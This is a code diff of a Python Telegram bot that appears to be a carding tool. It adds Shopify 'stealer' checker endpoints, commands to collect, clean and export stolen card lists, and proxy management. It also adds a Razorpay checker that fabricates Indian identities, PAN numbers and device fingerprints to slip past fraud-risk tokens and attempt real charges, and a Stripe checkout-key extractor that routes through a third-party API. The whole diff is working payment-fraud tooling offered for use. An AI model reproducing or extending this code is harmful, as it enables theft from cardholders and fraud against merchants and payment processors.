@@ -1,3 +1,8 @@
+
+
+
+PY icon
+all_in_one_bot
 # language: Python, file: updated.py, runtime: Python 3.10+ / Telethon, target: Telegram Bot API / MTProto
 # *Telethon get_permissions / GetParticipantRequest requires the bot to be present in target chats
 #  and can raise ChannelPrivateError or UserNotParticipantError if permissions or IDs are wrong.*
@@ -155,6 +160,7 @@ DEFAULT_SHOPIFY_APIS = [
     "https://shopix.up.railway.app/shopii",
     "http://144.126.158.37:8200/shopii",
     "https://shopify-stealer-3.onrender.com/shopii",
+    "https://babulaldaschandharharnacho.up.railway.app/shopify",
 ]
 
 def load_shopify_apis() -> list[str]:
@@ -944,6 +950,62 @@ def is_dead_site_error(msg):
     msg_lower = str(msg).lower()
     return any(x in msg_lower for x in _DEAD_INDICATORS)
 
+# ============================================================
+# UNIFIED PRICE EXTRACTION & FORMATTING HELPERS
+# ============================================================
+def _extract_price_from_payload(payload: dict) -> str:
+    if not isinstance(payload, dict):
+        return "-"
+    candidate_keys = (
+        "Price", "price", "Amount", "amount", "Total", "total",
+        "PriceAmount", "price_amount", "CheckoutPrice", "checkout_price",
+        "TotalAmount", "total_amount", "Subtotal", "subtotal", "Value", "value"
+    )
+    containers = [payload]
+    for ck in ("data", "result", "checkout", "payment", "quote", "order", "cart"):
+        sub = payload.get(ck)
+        if isinstance(sub, dict):
+            containers.append(sub)
+
+    for cont in containers:
+        for k in candidate_keys:
+            val = cont.get(k)
+            if val is None:
+                continue
+            if isinstance(val, (int, float)):
+                if float(val) > 0:
+                    return f"{float(val):.2f}" if "." in str(val) or float(val) % 1 != 0 else str(int(val))
+            elif isinstance(val, dict):
+                for sub_k in ("amount", "value", "price", "total", "formatted"):
+                    sv = val.get(sub_k)
+                    if sv is not None and str(sv).strip() not in ("", "-", "?", "none", "null", "n/a", "na"):
+                        return str(sv).strip()
+            else:
+                s = str(val).strip()
+                if s and s.lower() not in ("-", "?", "none", "null", "n/a", "na", "undefined"):
+                    m = re.search(r"(\d+(?:\.\d+)?)", s.replace(",", ""))
+                    if m:
+                        num_str = m.group(1)
+                        curr_m = re.search(r"\b([A-Za-z]{3})\b", s)
+                        if curr_m:
+                            return f"{num_str} {curr_m.group(1).upper()}"
+                        return num_str
+                    return s
+    return "-"
+
+def _format_gate_price_line(price_val, gate_label: str = "SHOPIFY PAYMENTS") -> str:
+    raw_p = str(price_val or "").strip()
+    if not raw_p or raw_p.lower() in ("-", "?", "none", "null", "n/a", "na", "undefined"):
+        return f"{gate_label} $0.00 USD"
+    m = re.search(r"(\d+(?:\.\d+)?)", raw_p.replace(",", ""))
+    if not m:
+        return f"{gate_label} $0.00 USD"
+    amt_str = m.group(1)
+    curr_m = re.search(r"\b([A-Za-z]{3})\b", raw_p)
+    curr = curr_m.group(1).upper() if curr_m else "USD"
+    return f"{gate_label} ${amt_str} {curr}"
+
+
 def parse_proxy_entry(proxy_str: str) -> dict | None:
     p = (proxy_str or "").strip()
     if not p:
@@ -1336,10 +1398,10 @@ async def check_card(card, site, proxy, session=None):
                 "card": card,
                 "retry": True,
                 "gateway": raw.get("Gateway", raw.get("Gate", raw.get("gateway", "𝘼𝙪𝙩𝙤 𝙎𝙝𝙤𝙥𝙞𝙛𝙮"))),
-                "price": raw.get("Price", raw.get("price", "-")),
+                "price": _extract_price_from_payload(raw),
                 "site": site
             }
-        price = raw.get('Price', raw.get('price', '-'))
+        price = _extract_price_from_payload(raw)
         gate = raw.get('Gateway', raw.get('Gate', raw.get('gateway', '𝘼𝙪𝙩𝙤 𝙎𝙝𝙤𝙥𝙞𝙛𝙮')))
         status_raw = raw.get('Status', raw.get('status', ''))
         status_str = str(status_raw).strip()
@@ -1615,16 +1677,13 @@ async def _format_hit_card(user_id, result, status, name, elapsed_sec=None, mask
     card_num = card_full.split("|")[0] if "|" in card_full else card_full
     display_card = _mask_card_details(card_full) if mask_card else card_full
     raw_block = _format_short_raw_two_lines(result.get("message", "") or "UNKNOWN", max_len=38)
-    gate_label = "SHOPIFY PAYMENTS"
-    price_val = str(result.get("price", "-") or "-").strip()
-    if price_val and price_val != "-":
-        clean_price = price_val.replace("$", "").strip()
-        if clean_price.lower().endswith("usd"):
-            amt_line = f"{gate_label} {clean_price.upper()}"
-        else:
-            amt_line = f"{gate_label} ${clean_price} USD"
-    else:
-        amt_line = gate_label
+    gate_label = str(result.get("gateway") or "SHOPIFY PAYMENTS").strip().upper()
+    if gate_label in ("AUTO SHOPIFY", "𝘼𝙐𝙏𝙊 𝙎𝙃𝙊𝙋𝙄𝙁𝙔", "SHOPIFY"):
+        gate_label = "SHOPIFY PAYMENTS"
+    price_val = result.get("price", "-")
+    if not price_val or str(price_val).strip().lower() in ("-", "?", "none", "null", "n/a", "na"):
+        price_val = _extract_price_from_payload(result if isinstance(result, dict) else {})
+    amt_line = _format_gate_price_line(price_val, gate_label=gate_label)
 
     brand, bin_type, level, bank, country, flag = await get_bin_info(card_num)
     type_label = f"[ {str(bin_type or 'CARD').upper()} ]"
@@ -4926,6 +4985,791 @@ async def admin_only_panel_cmd(event):
     )
     await event.reply(premium_emoji(msg), parse_mode="html")
 
+
+import string as _std_string
+import hashlib as _std_hashlib
+from urllib.parse import urlparse as _urlparse, parse_qs as _parse_qs, quote as _url_quote
+import requests as _req_lib
+
+try:
+    _req_lib.packages.urllib3.disable_warnings()
+except Exception:
+    pass
+
+try:
+    from curl_cffi import requests as _curl_requests
+except ImportError:
+    _curl_requests = None
+
+PRICE_FILTERS_FILE = "price_filters.json"
+DEFAULT_PRICE_FILTERS = [
+    {"name": "0~10", "min": 0.0, "max": 10.0},
+    {"name": "10~50", "min": 10.0, "max": 50.0},
+    {"name": "50~200", "min": 50.0, "max": 200.0},
+    {"name": "200+", "min": 200.0, "max": 999999.0},
+    {"name": "All Sites", "min": 0.0, "max": 999999.0, "all": True},
+]
+COLLECT_DATA = {}
+
+async def load_price_filters():
+    if not os.path.exists(PRICE_FILTERS_FILE):
+        return {"shopify_global": list(DEFAULT_PRICE_FILTERS)}
+    try:
+        async with aiofiles.open(PRICE_FILTERS_FILE, "r", encoding="utf-8") as f:
+            data = json.loads(await f.read())
+        return data if isinstance(data, dict) else {"shopify_global": list(DEFAULT_PRICE_FILTERS)}
+    except Exception:
+        return {"shopify_global": list(DEFAULT_PRICE_FILTERS)}
+
+async def save_price_filters(data):
+    async with aiofiles.open(PRICE_FILTERS_FILE, "w", encoding="utf-8") as f:
+        await f.write(json.dumps(data, indent=2))
+
+@bot.on(events.NewMessage(pattern=r'^/setfilter\s+(\S+)\s+(\d+(?:\.\d+)?)-(\d+(?:\.\d+)?)\s+(.+)$'))
+async def set_price_filter_cmd(event):
+    if not _is_owner_or_admin(event.sender_id):
+        return
+    gateway = event.pattern_match.group(1).strip().lower()
+    min_v = float(event.pattern_match.group(2))
+    max_v = float(event.pattern_match.group(3))
+    name = event.pattern_match.group(4).strip().strip('"').strip("'")
+    filters = await load_price_filters()
+    filters.setdefault(gateway, []).append({"name": name, "min": min_v, "max": max_v})
+    await save_price_filters(filters)
+    await event.reply(premium_emoji(f"✅ <b>Filter Added:</b> <code>{name}</code> (<code>${min_v:.2f} - ${max_v:.2f}</code>)"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/listfilters(?:@\w+)?$'))
+async def list_price_filters_cmd(event):
+    if not _is_owner_or_admin(event.sender_id):
+        return
+    filters = await load_price_filters()
+    lines = ["🔧 <b>PRICE FILTERS</b>"]
+    for gw, flist in filters.items():
+        lines.append(f"🛒 <b>{gw.upper()}</b>")
+        for idx, item in enumerate(flist, 1):
+            lines.append(f"  {idx}. <code>{item.get('name')}</code> (<code>{item.get('min', 0)}-{item.get('max', 0)}</code>)")
+    await event.reply(premium_emoji("\n".join(lines)), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/removefilter\s+(\S+)\s+(\d+)$'))
+async def remove_price_filter_cmd(event):
+    if not _is_owner_or_admin(event.sender_id):
+        return
+    gw = event.pattern_match.group(1).strip().lower()
+    idx = int(event.pattern_match.group(2)) - 1
+    filters = await load_price_filters()
+    if gw not in filters or idx < 0 or idx >= len(filters[gw]):
+        await event.reply(premium_emoji("❌ Invalid gateway or filter number."), parse_mode="html")
+        return
+    removed = filters[gw].pop(idx)
+    await save_price_filters(filters)
+    await event.reply(premium_emoji(f"🗑 <b>Filter Removed:</b> <code>{removed.get('name')}</code>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/chkproxy\s+(\S+)'))
+async def check_single_proxy_cmd(event):
+    if not _is_any_admin(event.sender_id):
+        return
+    px = event.pattern_match.group(1).strip()
+    msg = await event.reply(premium_emoji(f"🔄 Checking proxy: <code>{px}</code>..."), parse_mode="html")
+    res = await test_proxy(px)
+    if res.get("status") == "alive":
+        await msg.edit(premium_emoji(f"✅ <b>PROXY ALIVE!</b> (<code>{res.get('ms', 0)}ms</code>)\n<code>{px}</code>"), parse_mode="html")
+    else:
+        await msg.edit(premium_emoji(f"❌ <b>PROXY DEAD!</b>\n<code>{px}</code>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/rmproxy\s+(\S+)'))
+async def remove_single_proxy_cmd(event):
+    if not _is_any_admin(event.sender_id):
+        return
+    target = event.pattern_match.group(1).strip()
+    cur = load_proxies()
+    if target not in cur:
+        await event.reply(premium_emoji(f"❌ Proxy not found: <code>{target}</code>"), parse_mode="html")
+        return
+    new_list = [p for p in cur if p != target]
+    async with aiofiles.open(PROXY_FILE, "w", encoding="utf-8") as f:
+        for p in new_list:
+            await f.write(f"{p}\n")
+    await event.reply(premium_emoji(f"✅ <b>Proxy Removed!</b> Remaining: <code>{len(new_list)}</code>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/rmproxyindex\s+([0-9,\s]+)$'))
+async def remove_proxy_by_index_cmd(event):
+    if not _is_any_admin(event.sender_id):
+        return
+    raw_idx = event.pattern_match.group(1).strip()
+    indices = {int(x.strip()) - 1 for x in raw_idx.split(",") if x.strip().isdigit()}
+    cur = load_proxies()
+    if not cur:
+        await event.reply(premium_emoji("❌ proxy.txt is empty."), parse_mode="html")
+        return
+    removed = [p for i, p in enumerate(cur) if i in indices]
+    kept = [p for i, p in enumerate(cur) if i not in indices]
+    if not removed:
+        await event.reply(premium_emoji("❌ Koi valid index nahi mila."), parse_mode="html")
+        return
+    async with aiofiles.open(PROXY_FILE, "w", encoding="utf-8") as f:
+        for p in kept:
+            await f.write(f"{p}\n")
+    await event.reply(premium_emoji(f"✅ Removed <code>{len(removed)}</code> proxy(s). Remaining: <code>{len(kept)}</code>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/clearproxy(?:@\w+)?$'))
+async def clear_all_proxies_cmd(event):
+    if not _is_any_admin(event.sender_id):
+        return
+    cur = load_proxies()
+    if not cur:
+        await event.reply(premium_emoji("❌ proxy.txt already empty hai."), parse_mode="html")
+        return
+    backup_fn = f"proxy_backup_{event.sender_id}_{int(time.time())}.txt"
+    async with aiofiles.open(backup_fn, "w", encoding="utf-8") as f:
+        for p in cur:
+            await f.write(f"{p}\n")
+    await event.reply(premium_emoji(f"📦 Backup of <code>{len(cur)}</code> proxies attached."), file=backup_fn, parse_mode="html")
+    try:
+        os.remove(backup_fn)
+    except Exception:
+        pass
+    async with aiofiles.open(PROXY_FILE, "w", encoding="utf-8") as f:
+        await f.write("")
+    await event.reply(premium_emoji("✅ <b>All proxies cleared!</b>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/getproxy(?:@\w+)?$'))
+async def get_all_proxies_cmd(event):
+    if not _is_any_admin(event.sender_id):
+        return
+    cur = load_proxies()
+    if not cur:
+        await event.reply(premium_emoji("❌ proxy.txt empty hai."), parse_mode="html")
+        return
+    if len(cur) <= 40:
+        plist = "\n".join(f"{i+1}. <code>{p}</code>" for i, p in enumerate(cur))
+        await event.reply(premium_emoji(f"📋 <b>Saved Proxies ({len(cur)}):</b>\n\n{plist}"), parse_mode="html")
+    else:
+        fn = f"proxies_{event.sender_id}_{int(time.time())}.txt"
+        async with aiofiles.open(fn, "w", encoding="utf-8") as f:
+            for p in cur:
+                await f.write(f"{p}\n")
+        await event.reply(premium_emoji(f"📋 <b>All Proxies ({len(cur)})</b>"), file=fn, parse_mode="html")
+        try:
+            os.remove(fn)
+        except Exception:
+            pass
+
+@bot.on(events.NewMessage(pattern=r'^/bin\s+(\d{6,16})'))
+async def bin_lookup_cmd(event):
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    bin_num = event.pattern_match.group(1).strip()[:6]
+    msg = await event.reply(premium_emoji(f"🔄 Looking up BIN <code>{bin_num}</code>..."), parse_mode="html")
+    brand, btype, level, bank, country, flag = await get_bin_info(bin_num)
+    await msg.edit(
+        premium_emoji(
+            f"🔍 <b>BIN LOOKUP</b>\n"
+            f"💳 <b>BIN:</b> <code>{bin_num}</code>\n"
+            f"🏷️ <b>Brand:</b> <code>{brand}</code> | <b>Type:</b> <code>{btype}</code>\n"
+            f"⭐ <b>Level:</b> <code>{level}</code>\n"
+            f"🏦 <b>Bank:</b> <code>{bank}</code>\n"
+            f"🌍 <b>Country:</b> <code>{country}</code> {flag}"
+        ),
+        parse_mode="html",
+    )
+
+@bot.on(events.NewMessage(pattern=r'^/clean(?:@\w+)?$'))
+async def clean_cards_file_cmd(event):
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    user_id = event.sender_id
+    if not (is_premium(user_id) or is_admin(user_id)):
+        await event.reply(premium_emoji("❌ Premium / Admin only."), parse_mode="html")
+        return
+    if not event.reply_to_msg_id:
+        await event.reply(premium_emoji("📄 Reply to a <code>.txt</code> file with <code>/clean</code>"), parse_mode="html")
+        return
+    rep = await event.get_reply_message()
+    if not rep or not rep.file or not str(rep.file.name).endswith(".txt"):
+        await event.reply(premium_emoji("❌ Sirf .txt file reply karo."), parse_mode="html")
+        return
+    status = await event.reply(premium_emoji("🔄 Cleaning cards file..."), parse_mode="html")
+    fpath = await rep.download_media()
+    try:
+        async with aiofiles.open(fpath, "r", encoding="utf-8", errors="ignore") as f:
+            content = await f.read()
+    finally:
+        try:
+            os.remove(fpath)
+        except Exception:
+            pass
+    cards = list(dict.fromkeys(extract_cc(content)))
+    if not cards:
+        await status.edit(premium_emoji("❌ File mein koi valid CC format nahi mila."), parse_mode="html")
+        return
+    now = datetime.now()
+    valid, expired = [], []
+    for c in cards:
+        parts = c.split("|")
+        y = int(parts[2]) if len(parts[2]) == 4 else 2000 + int(parts[2])
+        m = int(parts[1])
+        if y < now.year or (y == now.year and m < now.month):
+            expired.append(c)
+        else:
+            valid.append(c)
+    ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+    if valid:
+        vfile = f"valid_cards_{user_id}_{ts}.txt"
+        async with aiofiles.open(vfile, "w", encoding="utf-8") as f:
+            await f.write("\n".join(valid) + "\n")
+        await bot.send_message(user_id, premium_emoji(f"✅ <b>Valid Cards:</b> <code>{len(valid)}</code>"), file=vfile, parse_mode="html")
+        try:
+            os.remove(vfile)
+        except Exception:
+            pass
+    if expired:
+        efile = f"expired_cards_{user_id}_{ts}.txt"
+        async with aiofiles.open(efile, "w", encoding="utf-8") as f:
+            await f.write("\n".join(expired) + "\n")
+        await bot.send_message(user_id, premium_emoji(f"⏰ <b>Expired Cards:</b> <code>{len(expired)}</code>"), file=efile, parse_mode="html")
+        try:
+            os.remove(efile)
+        except Exception:
+            pass
+    await status.edit(premium_emoji(f"✅ <b>Clean Done!</b> Valid: <code>{len(valid)}</code> | Expired: <code>{len(expired)}</code>"), parse_mode="html")
+
+@bot.on(events.NewMessage(pattern=r'^/collect(?:@\w+)?$'))
+async def start_collect_cmd(event):
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    uid = event.sender_id
+    if not (is_premium(uid) or is_admin(uid)):
+        await event.reply(premium_emoji("❌ Premium / Admin only."), parse_mode="html")
+        return
+    COLLECT_DATA[uid] = {"cards": [], "expire": datetime.now() + timedelta(minutes=10)}
+    btns = [[Button.inline("✅ Export Collected", b"collect_export"), Button.inline("❌ Cancel", b"collect_cancel")]]
+    await event.reply(premium_emoji("📥 <b>Collect Mode ON!</b> Apne CC messages bhejo (10 min)."), buttons=btns, parse_mode="html")
+
+@bot.on(events.CallbackQuery(data=b"collect_export"))
+async def collect_export_cb(event):
+    uid = event.sender_id
+    rec = COLLECT_DATA.pop(uid, None)
+    if not rec or not rec.get("cards"):
+        await event.answer("❌ Koi cards collect nahi hue!", alert=True)
+        return
+    uniq = list(dict.fromkeys(rec["cards"]))
+    fn = f"collected_{uid}_{int(time.time())}.txt"
+    async with aiofiles.open(fn, "w", encoding="utf-8") as f:
+        await f.write("\n".join(uniq) + "\n")
+    await event.answer(f"✅ Exporting {len(uniq)} cards!", alert=False)
+    await bot.send_message(uid, premium_emoji(f"📥 <b>Collected Unique Cards:</b> <code>{len(uniq)}</code>"), file=fn, parse_mode="html")
+    try:
+        os.remove(fn)
+    except Exception:
+        pass
+
+@bot.on(events.CallbackQuery(data=b"collect_cancel"))
+async def collect_cancel_cb(event):
+    COLLECT_DATA.pop(event.sender_id, None)
+    await event.answer("❌ Cancelled", alert=False)
+    await event.edit(premium_emoji("❌ <b>Collect mode cancelled.</b>"), parse_mode="html")
+
+@bot.on(events.NewMessage(func=lambda e: e.sender_id in COLLECT_DATA and not (e.message.text or "").startswith("/")))
+async def collect_listener(event):
+    uid = event.sender_id
+    rec = COLLECT_DATA.get(uid)
+    if not rec:
+        return
+    if datetime.now() > rec["expire"]:
+        COLLECT_DATA.pop(uid, None)
+        return
+    found = extract_cc(event.message.text or "")
+    if found:
+        rec["cards"].extend(found)
+        await event.reply(premium_emoji(f"➕ Collected <code>{len(found)}</code> cards (Total: <code>{len(rec['cards'])}</code>)."), parse_mode="html")
+
+_RZP_BASE62 = "0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ"
+_RZP_FNAMES = ["Aarav", "Vivaan", "Aditya", "Vihaan", "Arjun", "Rohan", "Karan", "Rahul", "Vikram", "Sanjay"]
+_RZP_LNAMES = ["Sharma", "Patel", "Singh", "Verma", "Gupta", "Reddy", "Kumar", "Joshi", "Mehta", "Nair"]
+_RZP_STREETS = ["MG Road", "Park Street", "Linking Road", "Banjara Hills", "Civil Lines", "Connaught Place"]
+_RZP_CITIES = [("Mumbai", "400001"), ("Delhi", "110001"), ("Bangalore", "560001"), ("Pune", "411001")]
+
+def _rzp_check_sync(site_url: str, proxy_str: str | None, cc: str) -> str:
+    parts = cc.split("|")
+    cc_num, mm, yy, cvv = parts[0], parts[1].zfill(2), parts[2][-2:], parts[3]
+    name = f"{random.choice(_RZP_FNAMES)} {random.choice(_RZP_LNAMES)}"
+    phone = "+91" + str(random.choice([6, 7, 8, 9])) + "".join(str(random.randint(0, 9)) for _ in range(9))
+    email = name.lower().replace(" ", ".") + str(random.randint(10, 99)) + "@gmail.com"
+    city, pin = random.choice(_RZP_CITIES)
+    address = f"{random.randint(10, 999)} {random.choice(_RZP_STREETS)}, {city}-{pin}"
+    pan = "".join(random.choices(_std_string.ascii_uppercase, k=5)) + "".join(random.choices(_std_string.digits, k=4)) + random.choice(_std_string.ascii_uppercase)
+
+    h = _std_hashlib.sha1(secrets.token_bytes(16)).hexdigest()
+    ts = str(int(time.time() * 1000))
+    rnd = str(random.randrange(10**8)).zfill(8)
+    rzp_device_id = f"1.{h}.{ts}.{rnd}"
+    rzp_unified_session_id = "".join(secrets.choice(_RZP_BASE62) for _ in range(14))
+    page_origin = _urlparse(site_url).scheme + "://" + (_urlparse(site_url).hostname or "pages.razorpay.com")
+
+    session = _req_lib.Session()
+    if proxy_str:
+        px_u = _normalize_proxy_url(proxy_str)
+        if px_u:
+            session.proxies.update({"http": px_u, "https": px_u})
+
+    try:
+        js = session.get("https://checkout.razorpay.com/v1/checkout.js", verify=False, timeout=15).text
+        m_b = re.search(r'g="([a-f0-9]{40})"', js)
+        m_v = re.search(r'build_v1:"([a-f0-9]{40})"', js)
+        BUILD = m_b.group(1) if m_b else "afa3662e035e66c495f2ddc21c6f030530870f53"
+        BUILD_V1 = m_v.group(1) if m_v else "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
+    except Exception:
+        BUILD = "afa3662e035e66c495f2ddc21c6f030530870f53"
+        BUILD_V1 = "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
+
+    ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+    r = session.get(site_url, verify=False, timeout=25, headers={"Accept": "text/html,*/*", "User-Agent": ua})
+    m = re.search(r"var data = ({.*?});", r.text, re.DOTALL)
+    if not m:
+        return "Razorpay page data not found"
+    init_data = json.loads(m.group(1))
+    if "error_code" in init_data:
+        return str(init_data.get("message", "Razorpay page error"))[:160]
+
+    kyid = init_data["key_id"]
+    plink = init_data["payment_link"]["id"]
+    ppid = init_data["payment_link"]["payment_page_items"][0]["id"]
+    klh = init_data.get("keyless_header", "")
+    try:
+        item_amt = init_data["payment_link"]["payment_page_items"][0].get("item", {}).get("amount")
+        amo = int(item_amt) if item_amt else int(init_data["payment_link"].get("min_amount_value", 100))
+    except Exception:
+        amo = 100
+    if amo < 1:
+        amo = 100
+
+    session.cookies.set("_rzp_unified_session_id", rzp_unified_session_id, domain=".razorpay.com")
+    h_order = {"Accept": "application/json, text/plain, */*", "Content-Type": "application/json", "Origin": page_origin, "Referer": page_origin + "/", "User-Agent": ua}
+    resp_o = session.post(f"https://api.razorpay.com/v1/payment_pages/{plink}/order", headers=h_order, json={"notes": {"comment": "", "name": name}, "line_items": [{"payment_page_item_id": ppid, "amount": amo}]}, verify=False, timeout=25)
+    od = json.loads(resp_o.text)
+    if "error" in od:
+        return str(od["error"].get("description", "Order failed"))[:160]
+    order_id = od["order"]["id"]
+    checkout_id = order_id.split("_")[1]
+
+    r_pub = session.get(
+        "https://api.razorpay.com/v1/checkout/public",
+        params={"traffic_env": "canary", "build": BUILD, "build_v1": BUILD_V1, "checkout_v2": "1", "new_session": "1", "keyless_header": klh, "rzp_device_id": rzp_device_id, "unified_session_id": rzp_unified_session_id},
+        headers={"Accept": "text/html,*/*", "Referer": page_origin + "/", "User-Agent": ua},
+        verify=False,
+        timeout=25,
+    )
+    m_st = re.search(r'window.session_token="([^"]+)"', r_pub.text)
+    sessid = m_st.group(1) if m_st else ""
+    if not sessid:
+        return "session_token not found"
+
+    token_b64 = base64.b64encode(json.dumps([
+        {"name": "sardine", "metadata": {"session_id": checkout_id}},
+        {"name": "stripe_radar", "metadata": {"session_id": "rse_" + "".join(secrets.choice(_std_string.ascii_letters + _std_string.digits) for _ in range(22))}},
+    ], separators=(",", ":")).encode()).decode()
+
+    h_create = {"Accept": "*/*", "Content-type": "application/x-www-form-urlencoded", "Origin": "https://api.razorpay.com", "Referer": f"https://api.razorpay.com/v1/checkout/public?traffic_env=canary&build={BUILD}&build_v1={BUILD_V1}&checkout_v2=1&new_session=1&unified_session_id={rzp_unified_session_id}&session_token={sessid}", "User-Agent": ua, "x-session-token": sessid}
+    data_create = {
+        "user_risk_providers_token": token_b64,
+        "notes[comment]": "", "notes[email]": email, "notes[phone]": phone[3:],
+        "notes[full_name_of_the_donor]": name, "notes[full_address_of_the_donor]": address, "notes[pan_number]": pan,
+        "payment_link_id": plink, "key_id": kyid, "contact": phone, "email": email, "currency": "INR",
+        "_[integration]": "payment_pages", "_[checkout_id]": checkout_id, "_[device.id]": rzp_device_id,
+        "_[library]": "checkoutjs", "_[platform]": "browser", "_[os]": "windows",
+        "_[referer]": site_url, "_[shield][fhash]": h, "_[shield][tz]": "330",
+        "_[device_id]": rzp_device_id, "_[build]": BUILD, "_[request_index]": "1",
+        "amount": amo, "order_id": order_id, "method": "card",
+        "card[number]": cc_num, "card[cvv]": cvv, "card[name]": name, "card[expiry_month]": mm, "card[expiry_year]": yy,
+        "save": "0",
+    }
+    r_final = session.post("https://api.razorpay.com/v1/standard_checkout/payments/create/ajax", params={"x_entity_id": order_id, "session_token": sessid, "keyless_header": klh}, headers=h_create, data=data_create, verify=False, timeout=25)
+    txt = r_final.text
+    try:
+        j = json.loads(txt)
+        if isinstance(j, dict) and "error" in j:
+            return str(j["error"].get("description", txt))[:180]
+        if isinstance(j, dict) and "payment_id" in j:
+            return f"CHARGED / payment_id: {j['payment_id']} | redirect: {str(j.get('redirect')).lower()}"
+    except Exception:
+        pass
+    return txt[:180]
+
+@bot.on(events.NewMessage(pattern=r'^/rzp(?:\s+([\s\S]+))?$'))
+async def razorpay_check_cmd(event):
+    if not await gate_user_access(event, require_full_check=True):
+        return
+    user_id = event.sender_id
+    if not (is_premium(user_id) or is_admin(user_id)):
+        await event.reply(premium_emoji("❌ Premium / Admin only."), parse_mode="html")
+        return
+    raw_arg = (event.pattern_match.group(1) or "").strip()
+    cards = extract_cc(raw_arg)
+    url_m = re.search(r'(https?://\S+)', raw_arg)
+    if not cards or not url_m:
+        await event.reply(premium_emoji("❌ <b>Usage:</b> <code>/rzp https://pages.razorpay.com/pl_xxxx 4111111111111111|12|2028|123</code>"), parse_mode="html")
+        return
+    card = cards[0]
+    rzp_url = url_m.group(1).strip()
+    proxies = load_proxies()
+    px = random.choice(proxies) if proxies else None
+    msg = await event.reply(premium_emoji(f"⚡ <b>Checking Razorpay...</b>\n<code>{card}</code>"), parse_mode="html")
+    t0 = time.monotonic()
+    try:
+        resp_txt = await asyncio.to_thread(_rzp_check_sync, rzp_url, px, card)
+    except Exception as e:
+        resp_txt = str(e)[:150]
+    elapsed = time.monotonic() - t0
+    is_hit = "payment_id:" in resp_txt.lower() or "charged" in resp_txt.lower()
+    st_label = "Charged" if is_hit else "Dead"
+    res_obj = {"status": st_label, "message": resp_txt, "card": card, "gateway": "RAZORPAY", "price": "1.00 INR"}
+    try:
+        sender = await event.get_sender()
+        fname = sender.first_name or "User"
+    except Exception:
+        fname = "User"
+    formatted = await _format_hit_card(user_id, res_obj, st_label, fname, elapsed_sec=elapsed, mask_card=False)
+    await msg.edit(premium_emoji(formatted), parse_mode="html")
+    if is_hit:
+        await send_realtime_hit_group(user_id, res_obj, st_label, fname, elapsed_sec=elapsed)
+
+STRIPE_API_EXTRACT = "https://rylax.pro/bot.js/process"
+STRIPE_UA_POOL = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+]
+WHOP_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+_STATE_ZIPS = {"NY": "10001", "CA": "90210", "TX": "75001", "FL": "33101", "IL": "60601"}
+_STATE_CITY = {"NY": "New York", "CA": "Los Angeles", "TX": "Dallas", "FL": "Miami", "IL": "Chicago"}
+
+def _hitter_proxy_url():
+    px_list = load_proxies()
+    if not px_list:
+        return None
+    raw = random.choice(px_list).strip()
+    if not raw or raw.startswith("#"):
+        return None
+    if raw.startswith(("http://", "https://", "socks4://", "socks5://")):
+        return raw
+    parsed = parse_proxy_entry(raw)
+    return parsed["url"] if parsed else f"http://{raw}"
+
+def _stripe_fresh_session():
+    b = secrets.token_hex(16)
+    return {
+        "guid": b[:8] + b[8:16] + "b",
+        "muid": b[16:24] + b[24:32] + "b",
+        "sid": b[32:40] + b[40:48] + "b",
+        "client_session_id": f"{secrets.token_hex(4)}-{secrets.token_hex(2)}-{secrets.token_hex(2)}-{secrets.token_hex(2)}-{secrets.token_hex(6)}",
+        "checkout_config_id": f"{secrets.token_hex(4)}-{secrets.token_hex(2)}-{secrets.token_hex(2)}-{secrets.token_hex(2)}-{secrets.token_hex(6)}",
+    }
+
+def _stripe_headers():
+    return {
+        "Sec-Ch-Ua-Platform": '"Windows"',
+        "User-Agent": random.choice(STRIPE_UA_POOL),
+        "Accept": "application/json",
+        "Sec-Ch-Ua": '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Origin": "https://checkout.stripe.com",
+        "Referer": "https://checkout.stripe.com/",
+    }
+
+async def stripe_extract_from_api(session, url, proxy_url=None):
+    try:
+        api_url = f"{STRIPE_API_EXTRACT}?url={_url_quote(url, safe='')}&cc=dummy"
+        async with session.get(api_url, headers={"User-Agent": random.choice(STRIPE_UA_POOL)}, proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=25)) as r:
+            if r.status != 200:
+                return None, None, None
+            d = await r.json(content_type=None)
+        if not isinstance(d, dict) or not d.get("success"):
+            return None, None, None
+        co = d.get("checkout_data") or {}
+        return co.get("pk_live"), co.get("cs_live"), (str(co["amount"]) if "amount" in co else None)
+    except Exception:
+        return None, None, None
+
+async def stripe_manual_extract(session, url, proxy_url=None):
+    m = re.search(r"cs_(live|test)_([a-zA-Z0-9_]+)", url)
+    if not m:
+        return None, None, None
+    cs = m.group(0)
+    pk = amt = None
+    try:
+        async with session.get(url, headers={"User-Agent": random.choice(STRIPE_UA_POOL)}, proxy=proxy_url, timeout=aiohttp.ClientTimeout(total=15)) as r:
+            if r.status != 200:
+                return None, cs, None
+            content = await r.text()
+        for p in [r"(pk_live_[a-zA-Z0-9_]{40,150})", r"(pk_test_[a-zA-Z0-9_]{40,150})"]:
+            mm = re.search(p, content)
+            if mm:
